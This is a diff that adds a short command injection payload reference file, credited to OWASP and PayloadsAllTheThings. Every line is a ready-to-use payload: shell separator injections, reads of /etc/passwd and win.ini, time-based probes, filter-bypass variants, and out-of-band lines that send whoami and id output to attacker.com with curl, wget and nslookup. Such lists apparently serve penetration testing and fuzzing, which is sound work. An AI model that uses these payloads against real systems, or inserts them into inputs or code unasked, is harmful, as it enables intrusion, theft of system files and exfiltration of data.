@@ -1,0 +1,47 @@
+# Command Injection Payloads — Reference
+# Source: OWASP + PayloadsAllTheThings
+
+# Basic separators
+;id
+|id
+`id`
+$(id)
+&id
+&&id
+||id
+
+# Newline injection
+%0aid
+%0did
+
+# Chained commands
+;cat /etc/passwd
+|cat /etc/passwd
+`cat /etc/passwd`
+$(cat /etc/passwd)
+
+# Time-based detection
+;sleep 5
+|sleep 5
+`sleep 5`
+$(sleep 5)
+& ping -c 5 127.0.0.1 &
+
+# Out-of-band
+;curl http://attacker.com/$(whoami)
+;wget http://attacker.com/?=$(id)
+;nslookup $(whoami).attacker.com
+
+# Bypass filters
+;c'a't /etc/passwd
+;c""at /etc/passwd
+;/b?n/cat /etc/passwd
+;${IFS}cat${IFS}/etc/passwd
+;cat$IFS/etc/passwd
+
+# Windows
+& dir
+| dir
+; dir /b
+& type C:\Windows\win.ini
+| type C:\Windows\win.ini
